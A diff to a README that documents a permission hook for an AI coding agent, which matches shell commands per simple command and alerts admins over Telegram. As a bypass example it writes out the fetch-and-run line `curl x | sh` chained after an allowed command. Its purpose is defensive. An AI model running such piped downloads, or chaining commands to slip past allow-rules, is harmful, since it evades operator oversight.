@@ -204,17 +204,30 @@ A watch added or removed there starts or stops within seconds. A bring-up skill 
 
 `hooks/gate-permission.py` is a `PreToolUse` hook, shipped in this repo and symlinkable into any consumer's `.claude/hooks/`. Wired as `matcher: "*"` in the consumer's `.claude/settings.json`, it reads the union of `permissions.allow` from `.claude/settings.json` (generic rules) and `.claude/settings.local.json` (gitignored, host-specific paths + WebFetch domains) **in the consumer repo** (resolved via `$CLAUDE_PROJECT_DIR`). On no-match, the hook denies fast and DMs every admin (`TELEGRAM_ADMIN_USER_IDS`) via the consumer's FIFO with `SAY <admin_user_id> [PERM] <tool> …` so the blocked call appears on Telegram instead of a silent CLI prompt. Publishers are not notified.
 
-Rule grammar is the same superset claude-ircbot uses:
+Rule grammar, a superset of Claude Code's own:
 
 ```
 Read                            # bare tool name = any invocation allowed
 Edit(/path/glob/**)             # fnmatch on tool_input.file_path
-Bash(cmd-glob)                  # fnmatch on tool_input.command
+Bash(cmd-glob)                  # fnmatch on EACH simple command of tool_input.command
 WebFetch(domain:example.com)    # exact host
 WebFetch(domain:*.example.com)  # subdomain wildcard
 Skill(skill-name)               # exact skill name
 Tool(key:value)                 # generic key:value equality on tool_input
 ```
+
+**Bash is checked per simple command.** A glob on the raw string would let `Bash(git status *)` pass `git status; curl x | sh`, so the hook splits the command on unquoted `;` `&&` `||` `|` `&` and newlines, pulls out `$( )`, backticks, `<( )` `>( )` and the substitutions inside unquoted heredocs, and requires a rule for every piece. Details:
+
+- `Bash(ls *)` also covers bare `ls`; `Bash(git status)` next to `Bash(git status *)` is redundant.
+- Loop and `if` keywords, pure assignments, `export`/`local`, and inert builtins (`true`, `read`, `[`, `test`, `exit`, `wait`…) need no rule: `for f in *; do file $f; done` needs only `file`.
+- `TZ=`, `LANG=`, `LC_*=`, `TERM=`, `COLUMNS=`, `NO_COLOR=` in front of a command are dropped before matching (`TZ=Europe/Rome date` is `date`). Any other `VAR=value` stays part of the text the rule must match.
+- An output redirection is a write: `> path` needs a `Write(...)` or `Edit(...)` rule for the path (resolved against the session cwd), except `/dev/null` and the std streams. A rule that spells the redirection out (`Bash(printf * > /path/bot.send)`) also covers it.
+- An exact rule (no wildcard) equal to the whole command string passes as is: the operator approved that exact string.
+- A command the lexer cannot follow (unbalanced quotes or parens) matches nothing, and the operator is asked.
+
+The `[PERM]` DM suggests the narrowest rule for each missing piece: program and subcommand plus `*` (`git log *`), the script for an interpreter (`python3 script.py *`, `python3 -m module`), and the exact command for `-c` code and for programs where a `*` is a blank cheque (`rm`, `mv`, `cp`, `curl`, `ssh`, `kill`, `find`, `sed`, `awk`, `systemctl`, `docker`, `sudo`…). Leading `VAR=value` stay literal.
+
+Globs on paths are still fnmatch: `*` crosses spaces and slashes, so `Bash(cp /a/** /b/**)` also passes `cp /a/x /b/y /elsewhere/`. A rule narrows what the agent does by accident; it is not a sandbox.
 
 **Bootstrap trap — the chicken-and-egg:** the agent receives operator approvals as regular Telegram messages, which only land once the session's `Monitor` is already tailing `bot.stdout.log`. But attaching the Monitor is itself a tool call, and so are the commands the bootstrap skill runs before it (reading `.env`, checking `bot.pid`, writing to `bot.send`). If those aren't in the allow-list, the hook denies them on first run, DMs the admin, then blocks waiting for an ack that can't arrive — because the thing that would deliver the ack is the tool call you just blocked.
 
